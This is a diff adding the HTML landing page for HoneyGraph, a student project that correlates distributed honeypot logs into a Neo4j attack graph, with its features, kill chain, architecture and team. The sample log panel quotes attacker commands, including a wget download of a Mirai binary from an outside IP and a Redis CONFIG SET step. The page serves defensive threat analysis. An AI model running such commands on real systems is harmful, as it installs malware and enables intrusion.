@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en" xmlns:th="http://www.thymeleaf.org" xmlns:sec="http://www.thymeleaf.org/extras/spring-security">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>HoneyGraph · Graph-Based Threat Intelligence</title>
+  <meta name="description" content="HoneyGraph turns logs from distributed honeypots into a connected Neo4j attack graph to reveal recurring attackers, botnets and coordinated campaigns.">
+  <link rel="icon" href="/favicon.svg" type="image/svg+xml">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Commissioner:wght@400;500;600;700;800&family=Overpass:wght@600;700;800&family=Source+Code+Pro:wght@400;600&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/css/base.css">
+  <link rel="stylesheet" href="/css/landing.css">
+</head>
+<body class="lp">
+
+<nav class="lp-nav" id="nav">
+  <div class="container">
+    <a class="lp-brand" href="/"><img src="/img/logo.svg" alt="">HoneyGraph</a>
+    <div class="lp-links">
+      <a href="#problem">Why graphs</a>
+      <a href="#features">Features</a>
+      <a href="#how">How it works</a>
+      <a href="#killchain">Kill chain</a>
+      <a href="#architecture">Architecture</a>
+      <a href="#team">Team</a>
+    </div>
+    <div class="actions">
+      <a class="btn btn-ghost" href="/swagger-ui.html">API</a>
+      <a class="btn btn-primary" href="/app/dashboard" sec:authorize="isAuthenticated()">Open console <i data-lucide="arrow-right"></i></a>
+      <a class="btn btn-primary" href="/login" sec:authorize="!isAuthenticated()">Sign in <i data-lucide="arrow-right"></i></a>
+    </div>
+  </div>
+</nav>
+
+<header class="hero">
+  <div class="container">
+    <div class="hero-grid">
+      <div>
+        <span class="eyebrow"><b>New</b> Graph-based threat intelligence for honeynets</span>
+        <h1>Stop reading honeypot logs. <span class="hl">See the campaign.</span></h1>
+        <p class="lead">HoneyGraph collects attacks from honeypots in many regions and merges them into one Neo4j attack graph. Attackers, payloads, techniques and infrastructure become connected nodes, so recurring threat actors and botnets stand out right away.</p>
+        <div class="hero-ctas">
+          <a class="btn btn-primary btn-lg" href="/app/dashboard">Launch the console <i data-lucide="arrow-right"></i></a>
+          <a class="btn btn-lg" href="#how"><i data-lucide="play-circle"></i>See how it works</a>
+        </div>
+        <div class="stack-row">
+          <span class="k">Built with</span>
+          <span class="pill">Spring Boot 3</span><span class="pill">Neo4j</span><span class="pill">MITRE ATT&amp;CK</span>
+          <span class="pill">Cyber Kill Chain</span><span class="pill">STIX 2.1</span>
+        </div>
+      </div>
+
+      <div class="hero-visual" aria-hidden="true">
+        <div class="viz-card">
+          <div class="viz-bar"><i></i><i></i><i></i><span style="margin-left:8px">global-attack-graph</span><span class="live">live</span></div>
+          <canvas id="hero-canvas"></canvas>
+        </div>
+        <div class="float-card fc-1">
+          <span class="ic"><i data-lucide="boxes"></i></span>
+          <div><b>Botnet cluster detected</b><span>23 IPs share mirai.arm7 · 4 sensors</span></div>
+        </div>
+        <div class="float-card fc-2">
+          <span class="ic"><i data-lucide="git-merge"></i></span>
+          <div><b>Hidden link found</b><span>2 attackers → same C2 server</span></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="counters" id="counters">
+      <div class="counter"><b data-count="sessions">0</b><span>attack sessions captured</span></div>
+      <div class="counter"><b data-count="attackers">0</b><span>unique attackers profiled</span></div>
+      <div class="counter"><b data-count="malware">0</b><span>malware samples tracked</span></div>
+      <div class="counter"><b data-count="relationships">0</b><span>relationships mapped</span></div>
+    </div>
+  </div>
+</header>
+
+<section class="block" id="problem">
+  <div class="container">
+    <div class="section-head reveal">
+      <div class="kicker">The problem</div>
+      <h2>Honeypots catch everything. Analysts drown in it.</h2>
+      <p>Every honeypot writes its own isolated log. It is hard to tell, by hand, that the same botnet hit five sensors with the same payload from forty addresses. HoneyGraph models the links between attacks, not just the attacks themselves.</p>
+    </div>
+    <div class="compare">
+      <div class="card-x before reveal">
+        <h3><i data-lucide="file-text"></i>Isolated log files</h3>
+        <p class="muted">Each sensor in its own silo, each event judged alone.</p>
+        <div class="logs">
+          <div>2026-10-11T09:14:02Z hp-hyd-ssh login.failed root/xc3511 61.177.42.9</div>
+          <div>2026-10-11T09:14:05Z hp-mum-iot login.success admin/admin 113.160.8.77</div>
+          <div class="w">2026-10-11T09:14:06Z hp-mum-iot cmd "wget http://45.95.147.12/bins/mirai.arm7"</div>
+          <div>2026-10-11T09:14:11Z hp-fra-web GET /cgi-bin/luci/;stok=/locale 47.92.3.18</div>
+          <div class="r">2026-10-11T09:14:19Z hp-hyd-ssh file_download sha256=9f2c…e1 61.177.42.9</div>
+          <div>2026-10-11T09:14:23Z hp-sgp-db redis CONFIG SET dir /tmp 92.53.10.4</div>
+          <div>2026-10-11T09:14:25Z hp-vir-smb MS17-010 probe 114.35.91.2</div>
+          <div>…  12,408 more lines today</div>
+        </div>
+      </div>
+      <div class="card-x after reveal">
+        <h3><i data-lucide="waypoints"></i>One connected attack graph</h3>
+        <p class="muted">Identical entities are merged, so every new attack adds context.</p>
+        <ul class="checks">
+          <li><i data-lucide="check-circle-2"></i><span><b>Recurring attackers</b> are recognised across every sensor, with a risk score.</span></li>
+          <li><i data-lucide="check-circle-2"></i><span><b>Botnets and campaigns</b> show up as communities of IPs that share payloads, servers or credentials.</span></li>
+          <li><i data-lucide="check-circle-2"></i><span><b>Malware distribution servers</b> are ranked by PageRank centrality.</span></li>
+          <li><i data-lucide="check-circle-2"></i><span><b>Each attack is replayed</b> as a Cyber Kill Chain with mapped ATT&amp;CK techniques.</span></li>
+          <li><i data-lucide="check-circle-2"></i><span><b>Indicators are shared</b> as CSV block-lists or STIX 2.1 bundles.</span></li>
+        </ul>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="block alt" id="features">
+  <div class="container">
+    <div class="section-head center reveal">
+      <div class="kicker">Capabilities</div>
+      <h2>Everything an analyst needs to go from alert to attribution</h2>
+      <p>A full investigation workflow, from live collection to shareable intelligence.</p>
+    </div>
+    <div class="features">
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#ffbd5c 15%,transparent);color:#ffbd5c"><i data-lucide="waypoints"></i></div><h3>Interactive graph explorer</h3><p>Filter, expand, focus and trace hidden links between any two indicators, then export to Gephi.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#d3a6c4 15%,transparent);color:#d3a6c4"><i data-lucide="boxes"></i></div><h3>Botnet detection</h3><p>Louvain community detection on an attacker projection groups IPs into likely campaigns.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#ee7259 15%,transparent);color:#ee7259"><i data-lucide="server-crash"></i></div><h3>Infrastructure ranking</h3><p>Weighted PageRank shows the malware servers and payloads at the centre of the activity.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#c2a878 15%,transparent);color:#c2a878"><i data-lucide="route"></i></div><h3>Kill chain replay</h3><p>Each session is broken into entities and actions and laid out stage by stage.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#a4d4b0 15%,transparent);color:#a4d4b0"><i data-lucide="globe"></i></div><h3>Live threat map</h3><p>Server-sent events stream attacks from source to sensor on a live world map.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#ffb4ab 15%,transparent);color:#ffb4ab"><i data-lucide="siren"></i></div><h3>Graph-aware alerts</h3><p>Rules for compromises, cross-sensor scanning, malware campaigns and persistence.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#e0d3bd 15%,transparent);color:#e0d3bd"><i data-lucide="user-search"></i></div><h3>Threat actor profiles</h3><p>Risk scores, TTPs, payloads, credentials and look-alike attackers by weighted Jaccard similarity.</p></div>
+      <div class="feature reveal"><div class="fi" style="background:color-mix(in srgb,#7fa886 15%,transparent);color:#7fa886"><i data-lucide="share-2"></i></div><h3>Open intelligence</h3><p>REST API with OpenAPI docs, STIX 2.1 and CSV feeds, Cowrie ingestion and a Cypher console.</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="block" id="how">
+  <div class="container">
+    <div class="section-head center reveal">
+      <div class="kicker">How it works</div>
+      <h2>From raw packets to actionable intelligence in four stages</h2>
+    </div>
+    <div class="pipeline">
+      <div class="p-step reveal"><div class="num"><i data-lucide="radar"></i></div><h3>1 · Capture</h3><p>Distributed honeypots (SSH, Telnet, web, SMB, databases, ICS) report attacker sessions over an authenticated API.</p><div class="tags"><span class="tag">Cowrie</span><span class="tag">Dionaea</span><span class="tag">Conpot</span></div></div>
+      <div class="p-step reveal"><div class="num"><i data-lucide="filter"></i></div><h3>2 · Normalise</h3><p>Events are grouped into sessions, enriched with geo and ASN data, and mapped to ATT&amp;CK techniques and kill-chain stages.</p><div class="tags"><span class="tag">T1110</span><span class="tag">T1105</span><span class="tag">T1496</span></div></div>
+      <div class="p-step reveal"><div class="num"><i data-lucide="git-merge"></i></div><h3>3 · Correlate</h3><p>Each attack becomes a small graph that is merged into the global Neo4j attack graph. Correlation rules then fire.</p><div class="tags"><span class="tag">MERGE</span><span class="tag">Neo4j</span></div></div>
+      <div class="p-step reveal"><div class="num"><i data-lucide="sparkles"></i></div><h3>4 · Investigate</h3><p>Graph algorithms find botnets and key infrastructure, and analysts explore, attribute and share the results.</p><div class="tags"><span class="tag">PageRank</span><span class="tag">Louvain</span></div></div>
+    </div>
+  </div>
+</section>
+
+<section class="block alt" id="model">
+  <div class="container model">
+    <div class="reveal">
+      <div class="section-head" style="margin-bottom:24px">
+        <div class="kicker">Graph data model</div>
+        <h2>Nine entity types. One global graph.</h2>
+        <p>Identical entities seen by different sensors are merged into a single node. Every relationship carries a count and first/last-seen times, so the graph keeps growing in value.</p>
+      </div>
+      <div class="model-types" id="model-types"></div>
+    </div>
+    <div class="rels reveal">
+      <div class="rel"><span class="n" style="color:#ffb4ab">Attacker IP</span><span class="e">ATTACKED</span><span class="n" style="color:#ffbd5c">Honeypot</span></div>
+      <div class="rel"><span class="n" style="color:#ffb4ab">Attacker IP</span><span class="e">TRIED_CREDENTIAL</span><span class="n" style="color:#e0d3bd">Credential</span></div>
+      <div class="rel"><span class="n" style="color:#ffb4ab">Attacker IP</span><span class="e">USED_TECHNIQUE</span><span class="n" style="color:#d3a6c4">ATT&amp;CK Technique</span></div>
+      <div class="rel"><span class="n" style="color:#ffb4ab">Attacker IP</span><span class="e">DOWNLOADED</span><span class="n" style="color:#ee7259">Malware</span></div>
+      <div class="rel"><span class="n" style="color:#ee7259">Malware</span><span class="e">HOSTED_ON</span><span class="n" style="color:#ffb597">Distribution URL</span></div>
+      <div class="rel"><span class="n" style="color:#ffb4ab">Attacker IP</span><span class="e">LOCATED_IN · BELONGS_TO</span><span class="n" style="color:#a4d4b0">Country · ASN</span></div>
+      <div class="rel"><span class="n" style="color:#ffbd5c">Honeypot</span><span class="e">EXPOSES</span><span class="n" style="color:#c2a878">Service</span></div>
+    </div>
+  </div>
+</section>
+
+<section class="block" id="killchain">
+  <div class="container">
+    <div class="section-head reveal">
+      <div class="kicker">Cyber Kill Chain</div>
+      <h2>Every attack, read as a story</h2>
+      <p>Following the base paper, each session is shown as the steps of the Lockheed Martin Cyber Kill Chain. Analysts can see how far an attacker got, not only that they connected.</p>
+    </div>
+    <div class="kc">
+      <div class="kc-step reveal"><span class="n">01</span><i data-lucide="scan-search"></i><h4>Reconnaissance</h4><p>Port scans and service discovery</p></div>
+      <div class="kc-step reveal"><span class="n">02</span><i data-lucide="hammer"></i><h4>Weaponization</h4><p>Payloads prepared for delivery</p></div>
+      <div class="kc-step obs reveal"><span class="n">03</span><i data-lucide="send"></i><h4>Delivery</h4><p>Credential brute force and exploit delivery</p></div>
+      <div class="kc-step obs reveal"><span class="n">04</span><i data-lucide="unlock"></i><h4>Exploitation</h4><p>Successful logins and exploited services</p></div>
+      <div class="kc-step obs reveal"><span class="n">05</span><i data-lucide="download"></i><h4>Installation</h4><p>Malware downloads, cron and SSH-key persistence</p></div>
+      <div class="kc-step reveal"><span class="n">06</span><i data-lucide="radio-tower"></i><h4>Command &amp; Control</h4><p>Callbacks to attacker infrastructure</p></div>
+      <div class="kc-step reveal"><span class="n">07</span><i data-lucide="target"></i><h4>Objectives</h4><p>Cryptomining, DDoS, lateral movement</p></div>
+    </div>
+    <div class="kc-note"><i></i>Stages where honeypots give the richest evidence</div>
+  </div>
+</section>
+
+<section class="block alt" id="architecture">
+  <div class="container">
+    <div class="section-head center reveal">
+      <div class="kicker">Architecture</div>
+      <h2>A layered, scalable design</h2>
+      <p>Sensors stay simple, and the centralised pipeline does the enrichment and correlation.</p>
+    </div>
+    <div class="arch reveal">
+      <div class="layer"><div class="layer-name"><b>Presentation</b><span>Analyst-facing</span></div>
+        <div class="layer-items">
+          <div class="li"><b><i data-lucide="layout-dashboard"></i>Dashboard</b><span>KPIs, live map, feed</span></div>
+          <div class="li"><b><i data-lucide="waypoints"></i>Graph explorer</b><span>Cytoscape.js</span></div>
+          <div class="li"><b><i data-lucide="file-code-2"></i>REST API</b><span>OpenAPI / Swagger</span></div>
+          <div class="li"><b><i data-lucide="share-2"></i>Intel feeds</b><span>STIX 2.1, CSV, GEXF</span></div>
+        </div></div>
+      <div class="arch-arrow"><i data-lucide="arrow-up"></i>Server-sent events · JSON</div>
+      <div class="layer"><div class="layer-name"><b>Analytics</b><span>Graph data science</span></div>
+        <div class="layer-items">
+          <div class="li"><b><i data-lucide="crown"></i>PageRank</b><span>Infrastructure centrality</span></div>
+          <div class="li"><b><i data-lucide="boxes"></i>Louvain</b><span>Botnet communities</span></div>
+          <div class="li"><b><i data-lucide="users"></i>Jaccard</b><span>Attacker similarity</span></div>
+          <div class="li"><b><i data-lucide="gauge"></i>Risk model</b><span>0–100 actor scoring</span></div>
+        </div></div>
+      <div class="arch-arrow"><i data-lucide="arrow-up"></i>Cypher · Bolt</div>
+      <div class="layer"><div class="layer-name"><b>Storage</b><span>Graph repository</span></div>
+        <div class="layer-items">
+          <div class="li"><b><i data-lucide="database"></i>Neo4j</b><span>Durable attack graph</span></div>
+          <div class="li"><b><i data-lucide="cpu"></i>In-memory graph</b><span>Low-latency working copy</span></div>
+        </div></div>
+      <div class="arch-arrow"><i data-lucide="arrow-up"></i>Batched MERGE writes</div>
+      <div class="layer"><div class="layer-name"><b>Processing</b><span>Spring Boot pipeline</span></div>
+        <div class="layer-items">
+          <div class="li"><b><i data-lucide="filter"></i>Normaliser</b><span>Sessions, geo, ASN</span></div>
+          <div class="li"><b><i data-lucide="swords"></i>ATT&amp;CK mapper</b><span>20 techniques</span></div>
+          <div class="li"><b><i data-lucide="siren"></i>Alert engine</b><span>Graph-aware rules</span></div>
+          <div class="li"><b><i data-lucide="key"></i>Sensor auth</b><span>API key + RBAC</span></div>
+        </div></div>
+      <div class="arch-arrow"><i data-lucide="arrow-up"></i>HTTPS · X-Sensor-Key</div>
+      <div class="layer"><div class="layer-name"><b>Collection</b><span>Distributed sensors</span></div>
+        <div class="layer-items">
+          <div class="li"><b><i data-lucide="terminal"></i>SSH / Telnet</b><span>Hyderabad · Mumbai</span></div>
+          <div class="li"><b><i data-lucide="globe"></i>Web</b><span>Frankfurt</span></div>
+          <div class="li"><b><i data-lucide="shield"></i>SMB / MSSQL</b><span>Virginia</span></div>
+          <div class="li"><b><i data-lucide="factory"></i>DB / ICS</b><span>Singapore · São Paulo</span></div>
+        </div></div>
+    </div>
+  </div>
+</section>
+
+<section class="block" id="team">
+  <div class="container">
+    <div class="section-head reveal">
+      <div class="kicker">The project</div>
+      <h2>Built by Batch D12</h2>
+      <p>B.Tech final project in Cybersecurity, Department of Computer Science and Engineering.</p>
+    </div>
+    <div class="team">
+      <div class="team-card reveal">
+        <div class="inst">
+          <span class="badge-x"><i data-lucide="graduation-cap"></i></span>
+          <div><b style="font-size:17px">TKR College of Engineering &amp; Technology</b><div class="muted small">Autonomous · Department of CSE · Batch D12</div></div>
+        </div>
+        <div class="members">
+          <div class="member"><span class="av">RG</span><div><b>Rishik Garg</b><span>23K91A05L4</span></div></div>
+          <div class="member"><span class="av">VS</span><div><b>Vasam Sandeep</b><span>23K91A05R0</span></div></div>
+          <div class="member"><span class="av">RD</span><div><b>Rathnavath Devender</b><span>23K91A05K9</span></div></div>
+        </div>
+      </div>
+      <div class="paper-card reveal">
+        <div class="kicker">Base paper</div>
+        <h3 style="font-size:20px;margin-top:8px">Cyberattack Graph Modeling for Visual Analytics</h3>
+        <p class="muted small" style="margin-top:6px">M. Rabzelj, C. Bohak, L. Š. Južnič, A. Kos, U. Sedlar · IEEE Access, 2023 · DOI 10.1109/ACCESS.2023.3304640</p>
+        <blockquote>“We construct the attack graph by decomposing the intercepted attacks into a set of unique entities (nodes) and actions (edges) and merge them into a global attack graph.”</blockquote>
+        <p class="muted small">HoneyGraph implements this model and extends it with ATT&amp;CK mapping, live correlation alerts, actor risk scoring and STIX 2.1 sharing.</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="container">
+  <div class="cta reveal">
+    <h2>Ready to investigate?</h2>
+    <p>Import a Cowrie JSONL dataset or connect a sensor. An optional simulator, clearly labelled as synthetic, is available for demonstrations.</p>
+    <a class="btn btn-primary btn-lg" href="/app/dashboard">Open the analyst console <i data-lucide="arrow-right"></i></a>
+    
+  </div>
+</section>
+
+<footer class="lp-foot">
+  <div class="container">
+    <span class="lp-brand" style="font-size:15px"><img src="/img/logo.svg" alt="" style="width:24px;height:24px">HoneyGraph</span>
+    <span>Graph-Based Threat Intelligence Platform for Distributed Honeypot Networks · TKRCET Batch D12</span>
+    <span><a href="/swagger-ui.html">API docs</a> · <a href="/login">Sign in</a></span>
+  </div>
+</footer>
+
+<script src="https://unpkg.com/lucide@0.441.0/dist/umd/lucide.min.js"></script>
+<script src="/js/landing.js"></script>
+</body>
+</html>
